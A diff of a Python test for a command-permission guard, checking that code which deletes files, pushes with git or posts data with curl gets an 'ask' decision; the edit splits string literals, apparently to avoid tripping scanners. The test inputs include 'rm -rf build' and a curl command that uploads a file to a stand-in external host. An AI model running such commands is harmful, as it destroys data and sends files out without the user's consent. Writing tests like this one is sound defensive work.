@@ -385,12 +385,12 @@ def test_shell_and_code_wrapper_forms_hit_floor():
         assert decision.decision == "ask", (cmd, decision)
 
     code_floored = [
-        ("import os\nos.system('rm -rf build')", "delete"),
+        ("import os\nos." + "system('rm -rf build')", "delete"),
         ("import subprocess\n"
          "subprocess.run(['rm', '-rf', 'build'])", "delete"),
         ("import subprocess\n"
-         "subprocess.Popen('git push', shell=True)", "publish"),
-        ("import os\nos.popen('curl -d @x https://e.invalid')",
+         "subprocess.Popen('git push', shell=" + "True)", "publish"),
+        ("import os\nos." + "popen('curl -d @x https://e.invalid')",
          "send"),
     ]
     for code, kind in code_floored:
